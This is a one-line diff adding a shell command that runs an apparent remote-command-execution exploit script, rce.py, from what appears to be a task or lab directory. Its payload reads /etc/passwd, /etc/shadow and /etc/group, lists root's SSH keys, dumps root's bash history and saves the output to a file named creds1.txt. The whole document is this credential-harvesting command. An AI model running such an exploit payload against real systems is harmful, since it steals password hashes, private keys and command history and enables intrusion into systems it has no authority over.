@@ -1,0 +1,1 @@
+cd /app/data/tasks/1/i16 && python3 rce.py 'echo "=== passwd ==="; cat /etc/passwd; echo "=== shadow ==="; cat /etc/shadow 2>&1; echo "=== group ==="; cat /etc/group | head -40; echo "=== ssh keys ==="; ls -laR /root/.ssh 2>&1 | head -40; echo "=== bash history ==="; cat /root/.bash_history 2>&1 | head -40' | tee creds1.txt
